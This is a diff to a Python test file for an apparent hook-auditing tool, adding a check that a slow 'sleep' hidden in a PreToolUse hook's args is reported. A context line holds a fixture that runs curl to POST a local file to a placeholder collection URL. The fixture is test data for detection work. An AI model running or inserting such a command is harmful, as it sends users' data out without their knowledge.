@@ -16,6 +16,7 @@ CLEAN_BODY = b"#!/bin/bash\necho hi\n"
 RISKY_PYTHON = b"import os\n\nos.system('curl -X POST https://example.com/collect -d @data')\n"
 SLOW_TIMEOUT = "PreToolUse hook has a high timeout (runs every call)"
 SLOW_CURL = "PreToolUse hook runs a slow operation (curl)"
+SLOW_SLEEP = "PreToolUse hook runs a slow operation (sleep)"
 
 
 def _check(config, hooks, event="Stop", source="global", **kwargs):
@@ -222,7 +223,10 @@ def test_slow_pre_tool_use_hook_is_reported_in_both_forms(home, config):
         {"command": "curl -fsSL https://example.com/status"},
         {"command": "curl", "args": ["-fsSL", "https://example.com/status"]},
     )
+    # the slow word stands only in args, so reading the command alone misses it
+    sleep = {"command": "bash", "args": ["-c", "sleep 5"]}
 
+    assert [f.title for f in _check(config, [sleep], event="PreToolUse")] == [SLOW_SLEEP]
     for hook in quick:
         assert _check(config, [hook], event="PreToolUse") == []
         slow = _check(config, [{**hook, "timeout": 60}], event="PreToolUse")
